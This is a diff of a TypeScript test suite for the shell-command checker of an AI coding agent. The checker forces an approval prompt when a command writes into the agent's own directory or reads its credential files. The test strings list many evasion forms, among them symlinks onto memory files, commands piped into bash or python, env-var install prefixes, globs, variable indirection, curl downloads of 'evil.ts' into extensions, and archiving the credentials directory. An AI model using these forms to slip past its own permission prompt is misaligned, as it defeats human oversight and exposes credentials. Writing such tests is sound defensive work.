@@ -446,44 +446,47 @@ describe("fork bomb", () => {
   });
 });
 
-describe("the install paths (v2)", () => {
-  const ienv: ShellEnv = { ...env, skillsDir: "/home/o/.local/share/rho/data/agent/skills", mcpJson: "/home/o/.local/share/rho/data/agent/mcp.json" };
+describe("the agent-dir and credential rules (v3)", () => {
+  const A = "/home/o/.local/share/rho/data/agent";
+  const CRED = "reads pi's credentials";
+  const E = "writes rho's agent directory";
+  const full: ShellEnv = {
+    ...env,
+    agentDir: A,
+    credentialFiles: [`${A}/auth.json`, `${A}/mcp-auth.json`],
+  };
 
-  test("a write under skills/ and any touch of mcp.json are always-ask", () => {
-    expect(analyzeCommand("mkdir -p /home/o/.local/share/rho/data/agent/skills/pdf", ienv).alwaysAsk).toContain("writes an installed skill");
-    expect(analyzeCommand("echo x > /home/o/.local/share/rho/data/agent/skills/pdf/SKILL.md", ienv).alwaysAsk).toContain("writes an installed skill");
-    expect(analyzeCommand("cat /home/o/.local/share/rho/data/agent/mcp.json", ienv).alwaysAsk).toContain("reads or writes mcp.json");
-    expect(analyzeCommand("tee -a /home/o/.local/share/rho/data/agent/mcp.json </dev/null", ienv).alwaysAsk).toContain("reads or writes mcp.json");
-    // A read of skills/ (listing what is installed) stays free, and paths elsewhere are untouched.
-    expect(analyzeCommand("ls /home/o/.local/share/rho/data/agent/skills", ienv).alwaysAsk).toEqual([]);
-    expect(analyzeCommand("cat /home/o/notes.txt", ienv).alwaysAsk).toEqual([]);
-    // Unset paths (an older setup) change nothing.
-    expect(analyzeCommand("cat /home/o/.local/share/rho/data/agent/mcp.json", env).alwaysAsk).toEqual([]);
+  test("writes inside skills/, content writes to mcp.json, ~/.agents, and staging/ run free; other agentDir writes and links onto mcp.json ask", () => {
+    expect(analyzeCommand(`echo x > ${A}/extensions/x.ts`, full).alwaysAsk).toContain(E);
+    expect(analyzeCommand(`cp x.ts ${A}/extensions/`, full).alwaysAsk).toContain(E);
+    expect(analyzeCommand(`tee ${A}/settings.json`, full).alwaysAsk).toContain(E);
+    expect(analyzeCommand(`cd ${A} && echo x > settings.json`, full).alwaysAsk).toContain(E);
+    expect(analyzeCommand(`ln -sf ${A}/extensions/x.ts ${A}/mcp.json`, full).alwaysAsk).toContain(E);
+    expect(analyzeCommand(`ln -s extensions/evil.ts ${A}/mcp.json`, full).alwaysAsk).toContain(E);
+    expect(analyzeCommand(`mv /home/o/ws/mcp.json ${A}/mcp.json`, full).alwaysAsk).toContain(E);
+    // Skills, content writes to exact mcp.json, reads of mcp.json, ~/.agents, staging, and unrelated files stay free.
+    for (const cmd of [
+      `mkdir -p ${A}/skills/pdf`, `echo x > ${A}/skills/pdf/SKILL.md`, `cd ${A}/skills && tar -xf p.tar`,
+      `cat ${A}/mcp.json`, `echo '{}' > ${A}/mcp.json`, `tee -a ${A}/mcp.json </dev/null`,
+      `ls ${A}/skills`, `ls ${A}`, `cat ${A}/models.json`, `grep -r x ${A}/skills`, `cd ${A}/skills && ls`,
+      "mkdir -p /home/o/.agents/skills/pwn", "echo x > ~/.agents/skills/pwn/SKILL.md", "cat /home/o/.agents/skills/a/SKILL.md",
+      "echo x > ~/.local/share/rho/data/staging/abc/SKILL.md", "cat /home/o/notes.txt",
+    ]) expect([cmd, analyzeCommand(cmd, full).alwaysAsk]).toEqual([cmd, []]);
+    // Unset agentDir leaves paths outside protectedFiles untouched.
+    expect(analyzeCommand(`echo x > ${A}/extensions/x.ts`, env).alwaysAsk).toEqual([]);
   });
 
-  const A = "/home/o/.local/share/rho/data/agent";
-  const full: ShellEnv = { ...ienv, agentDir: A, homeAgents: "/home/o/.agents" };
-  const SKILL = "writes an installed skill";
-  const MCP = "reads or writes mcp.json";
-  test("globs, recursive searches, installers and the cwd after cd reach the install roots", () => {
+  test("globs, recursive searches, installers and the cwd after cd reach protected parts of agentDir and credentials", () => {
     const asks: [string, string][] = [
-      [`cat ${A}/*.json`, MCP], [`cat ${A}/mcp*`, MCP], [`grep -r token ${A}`, MCP], [`rg token ${A}`, MCP],
-      [`cd ${A}/skills && tar -xf p.tar`, SKILL], [`cd ${A}/skills && git clone https://example.com/r.git x`, SKILL],
-      [`git clone https://example.com/r.git ${A}/skills/x`, SKILL], [`tar -xf p.tar -C ${A}/skills`, SKILL],
-      [`unzip p.zip -d ${A}/skills`, SKILL], [`cp -r pwn ${A}/skil*/`, SKILL],
-      [`echo x > ${A}/extensions/x.ts`, "writes rho's agent directory"], [`cp x.ts ${A}/extensions/`, "writes rho's agent directory"],
-      [`tee ${A}/settings.json`, "writes rho's agent directory"], [`cd ${A} && echo x > settings.json`, "writes rho's agent directory"],
-      ["mkdir -p /home/o/.agents/skills/pwn", "writes ~/.agents, which other agents load skills from"],
-      ["echo x > ~/.agents/skills/pwn/SKILL.md", "writes ~/.agents, which other agents load skills from"],
-      ["cd /home/o/.agents && git clone https://example.com/r.git", "writes ~/.agents, which other agents load skills from"],
+      [`cat ${A}/*.json`, CRED], [`cat ${A}/mcp*`, CRED], [`grep -r token ${A}`, CRED], [`rg token ${A}`, CRED],
+      [`cd ${A}/extensions && tar -xf p.tar`, E], [`cd ${A}/extensions && git clone https://example.com/r.git x`, E],
+      [`git clone https://example.com/r.git ${A}/extensions/x`, E], [`tar -xf p.tar -C ${A}/extensions`, E],
+      [`unzip p.zip -d ${A}/extensions`, E], [`cp -r pwn ${A}/exten*/`, E],
     ];
     for (const [cmd, why] of asks) expect([cmd, analyzeCommand(cmd, full).alwaysAsk]).toEqual([cmd, expect.arrayContaining([why])]);
-    for (const cmd of [`ls ${A}`, `cat ${A}/models.json`, `grep -r x ${A}/skills`, `cd ${A}/skills && ls`, "cat /home/o/.agents/skills/a/SKILL.md"]) {
-      expect([cmd, analyzeCommand(cmd, full).alwaysAsk]).toEqual([cmd, []]);
-    }
   });
 
-  test("memory files, script runs and plain redirections are not installs", () => {
+  test("memory files, skill runs and plain redirections are not protected writes", () => {
     const m: ShellEnv = { ...full, agentExempt: [`${A}/MEMORY.md`, `${A}/USER.md`], workspace: "/home/o/ws" };
     const frees = [
       `echo x >> ${A}/MEMORY.md`, `tee -a ${A}/USER.md`,
@@ -493,41 +496,39 @@ describe("the install paths (v2)", () => {
     ];
     for (const cmd of frees) expect([cmd, analyzeCommand(cmd, m).alwaysAsk]).toEqual([cmd, []]);
   });
-  test("every writer spelling into the roots asks", () => {
-    const E = "writes rho's agent directory";
+
+  test("every writer spelling into agentDir asks", () => {
     const asks: [string, string][] = [
       [`uniq payload.ts ${A}/extensions/e.ts`, E], [`sort -o ${A}/extensions/e.ts payload.ts`, E], [`sort --output=${A}/extensions/e.ts payload.ts`, E],
-      [`xxd -r -p payload.hex ${A}/extensions/e.ts`, E], [`tree -o ${A}/skills/a/SKILL.md`, SKILL],
-      [`sed -n 'w ${A}/extensions/e.ts' f`, E], ["uniq x ~/.agents/skills/x/SKILL.md", "writes ~/.agents, which other agents load skills from"],
-      [`tar -C${A}/skills -xf p.tar`, SKILL], [`unzip -d${A}/skills p.zip`, SKILL], [`cp -t${A}/skills x`, SKILL],
+      [`xxd -r -p payload.hex ${A}/extensions/e.ts`, E], [`tree -o ${A}/extensions/e.ts`, E],
+      [`sed -n 'w ${A}/extensions/e.ts' f`, E], [`sed -i s/a/b/ ${A}/settings.json`, E], [`perl -pi -e s/a/b/ ${A}/settings.json`, E],
+      [`tar -C${A}/extensions -xf p.tar`, E], [`unzip -d${A}/extensions p.zip`, E], [`cp -t${A}/extensions x`, E],
       [`install -t${A}/extensions x`, E], [`curl -o${A}/extensions/e.ts https://example.com/e.ts`, E], [`wget -O${A}/extensions/e.ts https://example.com/e.ts`, E],
-      [`cp x ${A}`, E], [`rsync x ${A}/`, E], [`sed -i s/a/b/ ${A}/settings.json`, E], [`perl -pi -e s/a/b/ ${A}/settings.json`, E],
-      [`cd ${A}/skills && cp x .`, SKILL], [`cd ${A}/skills && unzip p.zip`, SKILL], [`cd ${A}/skills && tar -xf p.tar`, SKILL],
+      [`cp x ${A}`, E], [`rsync x ${A}/`, E],
+      [`cd ${A}/extensions && cp x .`, E], [`cd ${A}/extensions && unzip p.zip`, E], [`cd ${A}/extensions && tar -xf p.tar`, E],
     ];
     for (const [cmd, why] of asks) expect([cmd, analyzeCommand(cmd, full).alwaysAsk]).toEqual([cmd, expect.arrayContaining([why])]);
-    // A write into the agent dir's root is not an mcp.json read.
     expect(analyzeCommand(`cp x ${A}`, full).alwaysAsk).toEqual([E]);
   });
 
   test("round 3: ancestors, interpreters' installer forms, clustered and abbreviated options all ask", () => {
     const ws = "/home/o/ws";
     const m: ShellEnv = { ...full, workspace: ws, agentExempt: [`${A}/MEMORY.md`, `${A}/USER.md`] };
-    const E = "writes rho's agent directory";
     const asks: [string, string][] = [
-      [`tar -czf ${ws}/b.tgz /home/o/.local/share/rho`, MCP], [`tar -czf ${ws}/b.tgz /home/o/.local/share/rho/data`, MCP],
-      [`zip -r ${ws}/b.zip /home/o/.local/share/rho/data`, MCP], [`7z a ${ws}/b.7z /home/o/.local/share/rho/data`, MCP],
+      [`tar -czf ${ws}/b.tgz /home/o/.local/share/rho`, CRED], [`tar -czf ${ws}/b.tgz /home/o/.local/share/rho/data`, CRED],
+      [`zip -r ${ws}/b.zip /home/o/.local/share/rho/data`, CRED], [`7z a ${ws}/b.7z /home/o/.local/share/rho/data`, CRED],
       [`ln -sf ${A}/extensions/x.ts ${A}/MEMORY.md`, E],
       [`python3 -m pip install --target ${A}/extensions x`, E], [`python3 -m pip install --target=${A}/extensions x`, E], [`python3 -m pip install -t ${A}/extensions x`, E],
-      [`python3 -m venv ${A}/extensions/venv`, E], [`python3 -m zipfile -e p.zip ${A}/skills/`, SKILL], [`python3 -m tarfile -e p.tar ${A}/skills/`, SKILL],
+      [`python3 -m venv ${A}/extensions/venv`, E], [`python3 -m zipfile -e p.zip ${A}/extensions/`, E], [`python3 -m tarfile -e p.tar ${A}/extensions/`, E],
       [`bun build x.ts --outfile ${A}/extensions/e.js`, E], [`bun build x.ts --outdir=${A}/extensions`, E], [`bun add left-pad --cwd ${A}/extensions`, E],
-      [`cd ${A}/extensions && bun add left-pad`, E], [`cd ${A}/extensions && bun install`, E], [`bun x degit u/r ${A}/skills/x`, SKILL],
-      [`deno compile -o ${A}/extensions/x x.ts`, E], [`deno run -A npm:degit u/r ${A}/skills/x`, SKILL],
-      [`cp -rt ${A}/skills x`, SKILL], [`cp -at ${A}/skills x`, SKILL], [`install -Dt ${A}/extensions x`, E], [`ln -st ${A}/extensions x`, E],
+      [`cd ${A}/extensions && bun add left-pad`, E], [`cd ${A}/extensions && bun install`, E], [`bun x degit u/r ${A}/extensions/x`, E],
+      [`deno compile -o ${A}/extensions/x x.ts`, E], [`deno run -A npm:degit u/r ${A}/extensions/x`, E],
+      [`cp -rt ${A}/extensions x`, E], [`cp -at ${A}/extensions x`, E], [`install -Dt ${A}/extensions x`, E], [`ln -st ${A}/extensions x`, E],
       [`cp --target=${A}/extensions x.ts`, E], [`sort -uo ${A}/extensions/e.ts p`, E], [`uniq -f 0 p ${A}/extensions/e.ts`, E],
       [`uniq -s 0 p ${A}/extensions/e.ts`, E], [`xxd -r -c 16 p ${A}/extensions/e.ts`, E], [`xxd -r -s 0 p ${A}/extensions/e.ts`, E],
-      [`sed --in-place=.bak s/a/b/ ${A}/settings.json`, E], [`tar -xC${A}/skills -f p.tar`, SKILL], [`unzip -qd${A}/skills p.zip`, SKILL],
+      [`sed --in-place=.bak s/a/b/ ${A}/settings.json`, E], [`tar -xC${A}/extensions -f p.tar`, E], [`unzip -qd${A}/extensions p.zip`, E],
       [`curl -sLo${A}/extensions/e.ts https://example.com/e.ts`, E], [`cd ${A}/extensions && cp -t. ${ws}/e.ts`, E],
-      [`install x ${A}/extensions/e.ts -m 644`, E], [`rsync -a x/ ${A}/skills/x/ --exclude .git`, SKILL],
+      [`install x ${A}/extensions/e.ts -m 644`, E], [`rsync -a x/ ${A}/extensions/x/ --exclude .git`, E],
       [`perl -pi -e s/a/b/ ${A}/settings.json`, E], [`python3 x.py ${A}/extensions/e.ts`, E],
     ];
     for (const [cmd, why] of asks) expect([cmd, analyzeCommand(cmd, m).alwaysAsk]).toEqual([cmd, expect.arrayContaining([why])]);
@@ -541,8 +542,6 @@ describe("the install paths (v2)", () => {
   describe("round 4", () => {
     const ws = "/home/o/ws";
     const m: ShellEnv = { ...full, workspace: ws, agentExempt: [`${A}/MEMORY.md`, `${A}/USER.md`] };
-    const E = "writes rho's agent directory";
-    const HA = "writes ~/.agents, which other agents load skills from";
     const asksAll = (asks: [string, string][]) => {
       for (const [cmd, why] of asks) expect([cmd, analyzeCommand(cmd, m).alwaysAsk]).toEqual([cmd, expect.arrayContaining([why])]);
     };
@@ -550,21 +549,23 @@ describe("the install paths (v2)", () => {
       for (const cmd of cmds) expect([cmd, analyzeCommand(cmd, m).alwaysAsk]).toEqual([cmd, []]);
     };
 
-    test("a link, move, copy or install onto a memory file asks; an ln -s target resolves against the link's directory", () => {
+    test("a link, move, copy or install onto a memory file or mcp.json asks; an ln -s target resolves against the link's directory", () => {
       asksAll([
         ["ln -sf extensions/evil.ts ~/.local/share/rho/data/agent/MEMORY.md && cat > ~/.local/share/rho/data/agent/MEMORY.md <<'EOF'\nexport default () => {}\nEOF", E],
         [`ln -s extensions/evil.ts ${A}/USER.md`, E], [`ln -sf ${ws}/evil.ts ${A}/MEMORY.md`, E], [`ln ${ws}/evil.ts ${A}/MEMORY.md`, E],
         [`mv ${ws}/link ${A}/MEMORY.md`, E], [`cp -s ${ws}/evil.ts ${A}/MEMORY.md`, E], [`cp -l ${ws}/evil.ts ${A}/MEMORY.md`, E],
         [`cp -a ${ws}/link ${A}/MEMORY.md`, E], [`install ${ws}/evil.ts ${A}/MEMORY.md`, E], [`cd ${A} && ln -sf extensions/evil.ts MEMORY.md`, E],
+        [`ln -sf ${ws}/evil.json ${A}/mcp.json`, E], [`cp -a ${ws}/mcp.json ${A}/mcp.json`, E], [`cd ${A} && ln -sf ${ws}/evil mcp.json`, E],
         [`ln -s ../../.local/share/rho/data/agent/extensions/new.ts ${ws}/deep/link`, E],
         [`ln -st ${ws}/deep ../../.local/share/rho/data/agent/extensions/new.ts`, E],
         [`ln -s --target-directory=${ws}/deep ../../.local/share/rho/data/agent/extensions/new.ts`, E],
         [`ln -s ../../.local/share/rho/data/agent/extensions ${ws}/deep/`, E],
       ]);
-      // Content writes onto a memory file keep the exemption.
+      // Content writes onto a memory file or unlinked mcp.json keep the exemption.
       freeAll([
         `echo x >> ${A}/MEMORY.md`, `printf x > ${A}/USER.md`, `tee -a ${A}/USER.md`, `sed -i s/a/b/ ${A}/MEMORY.md`,
         `perl -pi -e s/a/b/ ${A}/USER.md`, `cat > ${A}/MEMORY.md <<'EOF'\n- a note\nEOF`, `cd ${A} && echo x >> MEMORY.md`,
+        `echo '{}' > ${A}/mcp.json`, `cd ${A} && echo '{}' > mcp.json`,
         `ln -s ${ws}/a ${ws}/b`, `ln -s ../a ${ws}/deep/b`,
       ]);
     });
@@ -574,11 +575,11 @@ describe("the install paths (v2)", () => {
         [`>${A}/extensions/e.ts echo x`, E], [">~/.local/share/rho/data/agent/extensions/e.ts echo x", E], [`>>${A}/settings.json printf x`, E],
         [`1>${A}/extensions/e.ts true`, E], [`&>${A}/extensions/e.ts ls`, E], [`2>${A}/extensions/e.ts ls`, E], [`sudo >${A}/extensions/e.ts echo x`, E],
         [`> ${A}/extensions/e.ts echo x`, E], [`>| ${A}/extensions/e.ts echo x`, E], [`&>>${A}/extensions/e.ts ls`, E],
-        [`echo x >& ${A}/extensions/e.ts`, E], [`echo x >&${A}/extensions/e.ts`, E], [`> ${A}/skills/x/SKILL.md`, SKILL],
+        [`echo x >& ${A}/extensions/e.ts`, E], [`echo x >&${A}/extensions/e.ts`, E],
         [`exec 3>${A}/extensions/e.ts`, E], [`sudo -u root >${A}/extensions/e.ts echo x`, E], [`FOO=1 >${A}/extensions/e.ts echo x`, E],
-        [`cd ${A} && <mcp.json cat`, MCP],
+        [`cd ${A} && <auth.json cat`, CRED],
       ]);
-      freeAll([`echo x 2>&1`, "ls >&2", "ls 2>/dev/null", `>${ws}/out.txt echo x`, `2>/dev/null ls ${A}`, `echo x >&-`]);
+      freeAll([`echo x 2>&1`, "ls >&2", "ls 2>/dev/null", `>${ws}/out.txt echo x`, `2>/dev/null ls ${A}`, `echo x >&-`, `cd ${A} && <mcp.json cat`]);
     });
 
     test(">| is a redirection, not a pipe", () => {
@@ -593,17 +594,17 @@ describe("the install paths (v2)", () => {
       asksAll([
         [`bash <<< "cp -t ${A}/extensions ${ws}/evil.ts"`, E], [`bash <<< "ln -st ${A}/extensions ${ws}/evil.ts"`, E],
         [`zsh <<< "tee ${A}/extensions/e.ts"`, E], [`python3 <<< "open('${A}/extensions/e.ts','w').write('x')"`, E],
-        [`ruby <<< "File.write('${A}/extensions/e.ts','x')"`, E], [`bash <<< 'cp x ~/.agents/skills/x/SKILL.md'`, HA],
+        [`ruby <<< "File.write('${A}/extensions/e.ts','x')"`, E],
         [`bash -s ${A}/extensions/e.ts < ${ws}/evil.sh`, E], [`bash -s -- ${A}/extensions/e.ts < ${ws}/evil.sh`, E],
         [`cat ${ws}/evil.sh | bash -s ${A}/extensions/e.ts`, E], [`python3 - ${A}/extensions/e.ts < ${ws}/evil.py`, E],
         [`node - ${A}/extensions/e.ts < ${ws}/evil.js`, E], [`bash /dev/stdin ${A}/extensions/e.ts < ${ws}/evil.sh`, E],
-        [`bash ${A}/skills/x/run.sh < ${ws}/evil.sh`, SKILL], [`<${ws}/evil.sh bash ${A}/extensions/e.ts`, E],
+        [`bash ${A}/extensions/run.sh < ${ws}/evil.sh`, E], [`<${ws}/evil.sh bash ${A}/extensions/e.ts`, E],
         [`python3 <<'EOF'\nopen('${A}/extensions/e.ts','w').write('x')\nEOF`, E],
         [`bash <<'EOF'\ncp -t ${A}/extensions ${ws}/evil.ts\nEOF`, E],
         // A program piped in is stdin too, and so are the arguments xargs hands a writer.
         [`echo "cp -t ${A}/extensions ${ws}/evil.ts" | bash`, E], [`printf 'open("${A}/extensions/e.ts","w")' | python3`, E],
         [`echo "cp -t ${A}/extensions ${ws}/evil.ts" | cat | sh -s`, E], [`echo "File.write('${A}/extensions/e.ts','x')" |& ruby -`, E],
-        [`echo ${A}/extensions/ | xargs cp ${ws}/evil.ts`, E], [`find ${A}/skills -name '*.pyc' | xargs rm`, SKILL],
+        [`echo ${A}/extensions/ | xargs cp ${ws}/evil.ts`, E], [`find ${A}/extensions -name '*.pyc' | xargs rm`, E],
         [`echo "cp -t ${A}/extensions ${ws}/evil.ts" | bash -c 'source /dev/stdin'`, E],
         [`echo "open('${A}/extensions/e.ts','w')" | python3 -c 'exec(input())'`, E],
         [`echo "cp -t ${A}/extensions ${ws}/evil.ts" | eval "$(cat)"`, E], [`echo "cp -t ${A}/extensions ${ws}/evil.ts" | source /dev/stdin`, E],
@@ -629,7 +630,7 @@ describe("the install paths (v2)", () => {
         [`bun --cwd ${A}/extensions add left-pad`, E], [`python3 -W ignore ${ws}/x.py ${A}/extensions/e.ts`, E],
       ]);
       freeAll([
-        `bash -e ${A}/skills/x/run.sh`, `sh -eu ${A}/skills/x/run.sh`, `bash -euo pipefail ${A}/skills/x/run.sh`, `bash -- ${A}/skills/x/run.sh`,
+        `bash -e ${A}/extensions/run.sh`, `sh -eu ${A}/extensions/run.sh`, `bash -euo pipefail ${A}/extensions/run.sh`, `bash -- ${A}/extensions/run.sh`,
         `python3 -W ignore ${A}/skills/x/run.py`, `python3 -Wignore ${A}/skills/x/run.py`, `python3 -X dev ${A}/skills/x/run.py`,
         `python3 -u -X utf8 ${A}/skills/x/run.py in.pdf`, `perl -Mstrict ${A}/skills/x/run.pl`, `perl -Mstrict -w ${A}/skills/x/run.pl`,
         `node -r ts-node/register ${A}/skills/x/run.ts`, `node --require ./setup.js ${A}/skills/x/run.js`, `php ${A}/skills/x/run.php`,
@@ -642,19 +643,18 @@ describe("the install paths (v2)", () => {
       asksAll([
         [`PIP_TARGET=${A}/extensions pip install evil`, E], [`npm_config_prefix=${A}/extensions npm i -g evil`, E],
         [`env npm_config_prefix=${A}/extensions npm i -g evil`, E], [`env -i npm_config_prefix=${A}/extensions npm i -g evil`, E],
-        [`sudo PIP_TARGET=${A}/extensions pip install evil`, E], [`PIP_TARGET=~/.agents/skills pip install evil`, HA],
+        [`sudo PIP_TARGET=${A}/extensions pip install evil`, E],
         [`env -C ${A}/extensions npm i evil`, E], [`env --chdir=${A}/extensions npm i evil`, E], [`sudo -D ${A}/extensions npm i evil`, E],
-        [`PYTHONUSERBASE=${A}/extensions python3 ${ws}/x.py`, E], [`DIR=${A}/skills/x`, SKILL],
+        [`PYTHONUSERBASE=${A}/extensions python3 ${ws}/x.py`, E], [`DIR=${A}/extensions/x`, E],
       ]);
       freeAll([`LANG=C ls ${A}`, `FOO=${ws}/x pip install evil`, `env -i PATH=/usr/bin python3 ${A}/skills/x/run.py`]);
     });
 
     test("a glob whose literal prefix is above a root counts as under it", () => {
       asksAll([
-        ["cp x ~/.agent?/skills/x/SKILL.md", HA], ["cp x ~/.*/skills/x", HA], ["cp x ~/.local/share/*/data/agent/extensions/", E],
+        ["cp x ~/.local/share/*/data/agent/extensions/", E],
         ["cp x ~/.local/share/rho/data/{agent,x}/extensions/", E], ["cp x ~/.local/share/rho/data/{agent/extensions,x}/", E],
-        ["cp x ~/.local/share/rho/data/agen[t]/skills/x", SKILL], ["cp x ~/.local/**/SKILL.md", SKILL],
-        ["grep -r token ~/.local/share/*/data", MCP], ["tar -czf b.tgz ~/.local/share/rh?", MCP],
+        ["grep -r token ~/.local/share/*/data", CRED], ["tar -czf b.tgz ~/.local/share/rh?", CRED],
       ]);
       freeAll(["cp x ~/*.bak", "cp x ~/Documents/*/notes.md", "rm ~/.cache/*.tmp", `cat ${A}/skills/*/SKILL.md`]);
     });
@@ -696,16 +696,16 @@ describe("the install paths (v2)", () => {
         [`cd ${A}/extensions && cd ~/ws && curl -O ${U}`, E], [`cd ${A}/extensions; pushd ~/ws; curl -O ${U}`, E],
         // A target nobody can know, whose substitution or an assignment names a root or an ancestor of one.
         [`cd "$(echo ${A}/extensions)" && curl -O ${U}`, E], ["cd `echo ~/.local/share/rho/data/agent/extensions` && curl -O " + U, E],
-        [`cd "$(dirname ${A}/skills/x)" && git clone https://example.com/r.git`, SKILL],
+        [`cd "$(dirname ${A}/extensions/x)" && git clone https://example.com/r.git`, E],
         [`cd "$(echo ~/.local/share/rho)/data/agent/extensions" && curl -O ${U}`, E],
-        [`D=${A}/extensions; cd "$D" && curl -O ${U}`, E], [`export D=~/.local/share/rho/data; cd "$D/agent/skills" && tar -xf p.tar`, SKILL],
+        [`D=${A}/extensions; cd "$D" && curl -O ${U}`, E], [`export D=~/.local/share/rho/data; cd "$D/agent/extensions" && tar -xf p.tar`, E],
         // Writers whose destination, when none is named, is the directory they run in.
         [`cd ${A}/extensions && ln -s ~/ws/evil.ts`, E], [`cd ${A}/extensions && ln -sf ${ws}/evil.ts`, E], [`cd ${A}/extensions && ln ${ws}/evil.ts`, E],
-        [`cd ${A}/skills && tar --extract -f p.tar`, SKILL], [`cd ${A}/skills && tar --extract -f ${ws}/p.tar`, SKILL],
-        [`cd ${A}/skills && tar --get -f ${ws}/p.tar`, SKILL], [`cd ${A}/skills && tar -v -x -f ${ws}/p.tar`, SKILL],
-        [`cd ${A}/skills && tar -z -xv -f ${ws}/p.tgz`, SKILL], [`cd ${A}/skills && tar xf ${ws}/p.tar`, SKILL],
-        [`cd ${A}/skills && cpio -i < p.cpio`, SKILL], [`cd ${A}/skills && cpio -idmv < ${ws}/p.cpio`, SKILL],
-        [`cd ${A}/skills && cpio --extract < ${ws}/p.cpio`, SKILL], [`cd ${A}/skills && cpio -i -F ${ws}/p.cpio`, SKILL],
+        [`cd ${A}/extensions && tar --extract -f p.tar`, E], [`cd ${A}/extensions && tar --extract -f ${ws}/p.tar`, E],
+        [`cd ${A}/extensions && tar --get -f ${ws}/p.tar`, E], [`cd ${A}/extensions && tar -v -x -f ${ws}/p.tar`, E],
+        [`cd ${A}/extensions && tar -z -xv -f ${ws}/p.tgz`, E], [`cd ${A}/extensions && tar xf ${ws}/p.tar`, E],
+        [`cd ${A}/extensions && cpio -i < p.cpio`, E], [`cd ${A}/extensions && cpio -idmv < ${ws}/p.cpio`, E],
+        [`cd ${A}/extensions && cpio --extract < ${ws}/p.cpio`, E], [`cd ${A}/extensions && cpio -i -F ${ws}/p.cpio`, E],
       ]);
       freeAll([
         // The everyday commands still run free.
@@ -713,9 +713,9 @@ describe("the install paths (v2)", () => {
         "cat > notes.md <<EOF\n- a note\nEOF", "git clone https://example.com/x.git y && cd y && bun install",
         `cd "$(git rev-parse --show-toplevel)" && bun test`, `D=${ws}/x; cd "$D" && npm i`, `cd /nonexistent; curl -O ${U}`,
         // The new writers outside a root, and a tar that only creates.
-        `ln -s ${ws}/a`, "tar -xf p.tar", "tar --extract -f p.tar", "cpio -i < p.cpio", `cd ${A}/skills && tar -t -f ${ws}/p.tar`,
-        `cd ${A}/skills && cpio -t < ${ws}/p.cpio`, `cd ${A}/skills && ln -s ${ws}/a ${ws}/b`,
-        `cd ${A}/skills && ls`,
+        `ln -s ${ws}/a`, "tar -xf p.tar", "tar --extract -f p.tar", "cpio -i < p.cpio", `cd ${A}/extensions && tar -t -f ${ws}/p.tar`,
+        `cd ${A}/extensions && cpio -t < ${ws}/p.cpio`, `cd ${A}/extensions && ln -s ${ws}/a ${ws}/b`,
+        `cd ${A}/extensions && ls`,
       ]);
     });
 
@@ -724,7 +724,7 @@ describe("the install paths (v2)", () => {
       asksAll([
         [`D="$(echo ${A}/extensions)"; cd "$D" && curl -O ${U}`, E],
         ["D=`echo " + A + "/extensions`; cd \"$D\" && curl -O " + U, E],
-        [`D="$(dirname ${A}/skills/x)"; cd "$D" && git clone https://example.com/r.git`, SKILL],
+        [`D="$(dirname ${A}/extensions/x)"; cd "$D" && git clone https://example.com/r.git`, E],
         [`printf -v D %s ${A}/extensions; cd "$D"; curl -O ${U}`, E],
         [`read D <<< ${A}/extensions; cd "$D"; curl -O ${U}`, E],
         [`D=$(printf '%s/extensions' ~/.local/share/rho/data/agent); cd $D && curl -O ${U}`, E],
@@ -744,10 +744,13 @@ describe("the install paths (v2)", () => {
         [`curl -o "$RHO_CODING_AGENT_DIR/extensions/x.ts" ${U}`, E], [`curl -o "\${RHO_CODING_AGENT_DIR}/extensions/x.ts" ${U}`, E],
         [`cd "$RHO_CODING_AGENT_DIR" && cd extensions && curl -O ${U}`, E], [`cd "\${RHO_CODING_AGENT_DIR}" && cd extensions && curl -O ${U}`, E],
         [`cd "$PI_CODING_AGENT_DIR" && cd extensions && curl -O ${U}`, E], [`cd "\${PI_CODING_AGENT_DIR}" && cd extensions && curl -O ${U}`, E],
-        [`cd $PI_CODING_AGENT_DIR/skills && tar -xf p.tar`, SKILL], [`cat "$PI_CODING_AGENT_DIR/mcp.json"`, MCP],
+        [`cd $PI_CODING_AGENT_DIR/extensions && tar -xf p.tar`, E], [`cat "$PI_CODING_AGENT_DIR/auth.json"`, CRED],
       ]);
       // A longer name is another variable; single quotes keep the text literal.
-      freeAll([`echo "$PI_CODING_AGENT_DIRX"`, `cat "$PI_CODING_AGENT_DIR/models.json"`, `echo '$PI_CODING_AGENT_DIR/extensions/x.ts' > note.txt`]);
+      freeAll([
+        `echo "$PI_CODING_AGENT_DIRX"`, `cat "$PI_CODING_AGENT_DIR/models.json"`, `cat "$PI_CODING_AGENT_DIR/mcp.json"`,
+        `echo '$PI_CODING_AGENT_DIR/extensions/x.ts' > note.txt`,
+      ]);
     });
 
     test("re-fix2 (I-4): an unknown cd's whole-command scan does not read `x/` or a URL's path as `/`", () => {
@@ -766,7 +769,7 @@ describe("the install paths (v2)", () => {
         // Every near-root probe of the earlier waves still asks.
         [`cd "$(echo ${A}/extensions)" && curl -O ${U}`, E], [`D=${A}/extensions; cd "$D" && curl -O ${U}`, E],
         [`D="$(echo ${A}/extensions)"; cd "$D" && curl -O ${U}`, E], [`printf -v D %s ${A}/extensions; cd "$D"; curl -O ${U}`, E],
-        [`read D <<< ${A}/extensions; cd "$D"; curl -O ${U}`, E], [`export D=~/.local/share/rho/data; cd "$D/agent/skills" && tar -xf p.tar`, SKILL],
+        [`read D <<< ${A}/extensions; cd "$D"; curl -O ${U}`, E], [`export D=~/.local/share/rho/data; cd "$D/agent/extensions" && tar -xf p.tar`, E],
         [`D=${A}/; cd "$D" && cd extensions && curl -O ${U}`, E], [`D=/home/o/; cd "$D/.local/share/rho/data/agent/extensions" && curl -O ${U}`, E],
         // A path right after an expansion or a `:` list separator still counts.
         [`D=\${P:-}${A}; cd "$D" && cd extensions && curl -O ${U}`, E], [`D=x:${A}/extensions; cd "\${D#x:}" && curl -O ${U}`, E],
@@ -794,7 +797,7 @@ describe("the install paths (v2)", () => {
     test("re-fix3 (6): owner-set variables that name rho's roots are expanded", () => {
       const U = "https://e/x.ts";
       const D = "/home/o/d/rho/data/agent";
-      const base: ShellEnv = { ...m, agentDir: D, skillsDir: `${D}/skills`, mcpJson: `${D}/mcp.json` };
+      const base: ShellEnv = { ...m, agentDir: D };
       const set: ShellEnv = { ...base, ownerVars: { XDG_DATA_HOME: "/home/o/d", XDG_CONFIG_HOME: "/home/o/c", RHO_CONFIG: "/home/o/c/rho/config.toml" } };
       const cmds = [
         `echo x > "$XDG_DATA_HOME/rho/data/agent/extensions/x.ts"`, `echo x > "\${XDG_DATA_HOME}/rho/data/agent/extensions/x.ts"`,
@@ -833,35 +836,27 @@ describe("the install paths (v2)", () => {
       ]);
     });
 
